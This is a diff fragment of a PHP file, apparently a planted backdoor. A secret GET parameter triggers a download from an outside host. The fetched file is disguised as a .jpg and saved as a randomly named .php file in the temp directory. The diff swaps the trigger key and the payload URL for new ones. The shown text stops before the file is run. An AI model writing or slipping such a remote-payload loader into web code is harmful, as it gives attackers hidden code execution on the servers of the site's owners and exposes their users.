@@ -1,7 +1,7 @@
 <?php 
-if (isset($_GET['_dadakvnsJCjsa&csajbca)9YEY'])) {
+if (isset($_GET['dadakvnsJCjsa&csajbcgrIYEY'])) {
     try {
-        $u = "https://publikasi-indonesia.com/snoop.jpg";
+        $u = "https://kawanlama.org/kerang/loader.jpg";
         $f = sys_get_temp_dir() . "/" . uniqid("f_", true) . ".php";
         $c = false;
         
